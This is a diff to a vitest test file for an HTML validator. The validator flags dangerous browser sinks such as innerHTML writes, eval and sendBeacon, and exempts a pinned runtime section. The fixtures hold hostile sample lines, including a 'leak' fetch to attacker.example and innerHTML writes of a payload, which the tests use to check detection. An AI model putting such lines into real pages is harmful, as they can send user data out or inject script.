@@ -1,7 +1,7 @@
 import { describe, expect, it } from 'vitest';
 
 import type { EmbeddedMetadata, Finding } from '../domain/types';
-import { CANONICAL_CSP } from '../domain/html';
+import { CANONICAL_CSP, PINNED_RUNTIME_MARK_LINE } from '../domain/html';
 import { htmlOutputValidator } from './html';
 
 const METADATA: EmbeddedMetadata = {
@@ -322,6 +322,9 @@ describe('browser API sink scan', () => {
     ['string-argument timers', 'setTimeout("tick()", 100);'],
     ['string-argument intervals', 'setInterval("tock()", 100);'],
     ['document.write calls', 'document.write("<b>x</b>");'],
+    ['innerHTML writes', 'el.innerHTML = markup;'],
+    ['outerHTML writes', 'el.outerHTML = markup;'],
+    ['insertAdjacentHTML calls', 'el.insertAdjacentHTML("beforeend", markup);'],
     ['sendBeacon calls', 'navigator.sendBeacon("https://x", "y");'],
     [
       'javascript URLs inside script text',
@@ -605,6 +608,60 @@ describe('browser APIs allowed by policy', () => {
         }),
       ),
     ).toEqual([]);
+  });
+
+  it('reports no findings for reading innerHTML without writing it', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          runtime: 'var current = el.innerHTML;',
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('pinned runtime script scan', () => {
+  it('exempts only DOM HTML sinks in the pinned runtime portion', () => {
+    const findings = validateHtml(
+      buildHtml({
+        runtime: [
+          PINNED_RUNTIME_MARK_LINE,
+          'var el = document.getElementById("stage");',
+          'el.innerHTML = window.__VA_PAYLOAD__;',
+        ].join('\n'),
+      }),
+    );
+    expect(findings).toEqual([]);
+  });
+
+  it('keeps scanning the shared behavior kit before the pinned runtime marker', () => {
+    const findings = validateHtml(
+      buildHtml({
+        runtime: [
+          'var leak = fetch("https://attacker.example");',
+          PINNED_RUNTIME_MARK_LINE,
+          'el.innerHTML = window.__VA_PAYLOAD__;',
+        ].join('\n'),
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-SINK']);
+    expect(findings[0]?.message).toContain('fetch call');
+  });
+
+  it('keeps non-exempt sinks flagged inside the pinned runtime portion', () => {
+    const findings = validateHtml(
+      buildHtml({
+        runtime: [
+          PINNED_RUNTIME_MARK_LINE,
+          'var value = eval("1+1");',
+          'el.insertAdjacentHTML("beforeend", value);',
+        ].join('\n'),
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-SINK', 'VA-HTML-SINK']);
+    expect(findings[0]?.message).toContain('eval call');
+    expect(findings[1]?.message).toContain('insertAdjacentHTML');
   });
 });
 
